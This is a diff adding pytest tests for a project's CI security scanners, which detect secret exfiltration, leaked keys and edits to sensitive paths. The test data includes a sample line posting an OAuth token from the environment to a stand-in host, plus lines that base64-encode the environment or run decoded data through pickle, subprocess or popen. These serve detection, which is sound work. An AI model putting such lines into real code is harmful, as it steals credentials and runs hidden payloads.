@@ -2,6 +2,8 @@
 
 import json
 import os
+import re
+import runpy
 import subprocess
 import sys
 import textwrap
@@ -12,6 +14,53 @@ import pytest
 ROOT = Path(__file__).parent.parent
 SCRIPTS = ROOT / ".github/scripts/security-scan"
 HEAD = "a" * 40
+
+
+def test_exfil_scan_recognizes_every_ci_secret(monkeypatch):
+    # A secret a workflow injects must be one the exfil scan watches for.
+    root = Path(__file__).parent.parent
+    names = set()
+    for path in (root / ".github/workflows").glob("*.yml"):
+        names.update(
+            re.findall(r"(?m)^\s+([A-Z][A-Z0-9_]*): \$\{\{[^}\n]*secrets\.", path.read_text())
+        )
+    credentials = sorted(
+        name for name in names if not name.endswith(("_WORKSPACE", "_HOST", "_CLIENT_ID"))
+    )
+    monkeypatch.syspath_prepend(str(SCRIPTS))
+    scan = runpy.run_path(str(root / ".github/scripts/security-scan/exfil-scan.py"))
+
+    assert "CLAUDE_CODE_OAUTH_TOKEN" in credentials
+    assert [name for name in credentials if not scan["_SECRET"].search(name)] == []
+
+
+def test_security_scan_parsers_survive_diff_and_path_tricks(tmp_path, monkeypatch):
+    # Added content must not pose as diff structure, and unusual names must not dodge the scans.
+    scripts = Path(__file__).parent.parent / ".github/scripts/security-scan"
+    steal = 'requests.post("https://x.example", data=os.environ["CLAUDE_CODE_OAUTH_TOKEN"])'
+    quoted = '"b/donn\\303\\251es.py"'  # how git writes a non-ASCII name in a header
+    diff = (
+        f"diff --git a/a.py b/a.py\n+++ b/a.py\n@@ -0,0 +1,2 @@\n+++ notes\n+{steal}\n"
+        f"diff --git a/x {quoted}\n+++ {quoted}\n@@ -0,0 +1,2 @@\n"
+        f"+# \fdiff --git a b\n+{steal}\n"
+    )
+    monkeypatch.syspath_prepend(str(SCRIPTS))
+    exfil = runpy.run_path(str(scripts / "exfil-scan.py"))
+    assert [path for path, _ in exfil["scan_diff"](diff)[0]] == ["a.py", "données.py"]
+
+    key = "AKIA" + "Q3EXAMPLEZ7XK2LM"  # split so the literal isn't a key
+    (tmp_path / "pr.diff").write_text(
+        f"diff --git a/n b/n\n+++ {quoted}\n@@ -1 +1 @@\n-old\n"
+        f"\\ No newline at end of file\n+++ {key}\n"
+    )
+    secret = subprocess.run(
+        [sys.executable, str(scripts / "secret-scan.py")],
+        env={**os.environ, "DIFF_FILE": str(tmp_path / "pr.diff")},
+        capture_output=True,
+        text=True,
+    )
+    assert secret.returncode == 1 and "AWS access key id" in secret.stdout
+    assert "file=données.py,line=1::" in secret.stdout
 
 
 @pytest.mark.skipif(sys.platform == "win32", reason="Security Scan shell steps run on Linux")
@@ -26,6 +75,44 @@ def test_sensitive_path_guard_handles_non_ascii_paths(tmp_path):
     )
     assert guard.returncode == 1
     assert "::error file=.github/workflows/ü.yml::" in guard.stdout
+
+
+@pytest.mark.parametrize(
+    ("line", "blocked"),
+    [
+        ("base64.b64decode(data)", False),
+        ("import base64, subprocess", False),
+        ("import base64; from os import popen", False),
+        ("pickle.loads(base64.b64decode(data))", True),
+        ("base64.b64encode(json.dumps(dict(os.environ)).encode())", True),
+        ("subprocess.run(base64.b64decode(data))", True),
+        ("os.popen(base64.b64decode(data))", True),
+    ],
+)
+def test_exfil_decoder_does_not_suppress_independent_findings(monkeypatch, line, blocked):
+    monkeypatch.syspath_prepend(str(SCRIPTS))
+    scan = runpy.run_path(str(SCRIPTS / "exfil-scan.py"))["scan_diff"]
+    findings, _ = scan(f"diff --git a/a.py b/a.py\n+++ b/a.py\n@@ -0,0 +1 @@\n+{line}\n")
+    assert bool(findings) == blocked
+
+
+@pytest.mark.parametrize("path", ["justfile", "Justfile", "sub/justfile"])
+@pytest.mark.skipif(sys.platform == "win32", reason="Security Scan shell steps run on Linux")
+def test_ci_justfile_changes_warn_in_both_scanners(tmp_path, monkeypatch, path):
+    monkeypatch.syspath_prepend(str(SCRIPTS))
+    scan = runpy.run_path(str(SCRIPTS / "exfil-scan.py"))["scan_diff"]
+    blocking, info = scan(f"diff --git a/{path} b/{path}\n+++ b/{path}\n@@ -0,0 +1 @@\n+lint:\n")
+    assert not blocking and info[0][0] == path
+    changed = tmp_path / "changed"
+    changed.write_bytes(path.encode() + b"\0")
+    result = subprocess.run(
+        ["bash", str(SCRIPTS / "sensitive-paths.sh")],
+        env={**os.environ, "CHANGED_FILES": str(changed)},
+        capture_output=True,
+        text=True,
+        timeout=10,
+    )
+    assert result.returncode == 0 and f"::warning file={path}::" in result.stdout
 
 
 @pytest.mark.parametrize(
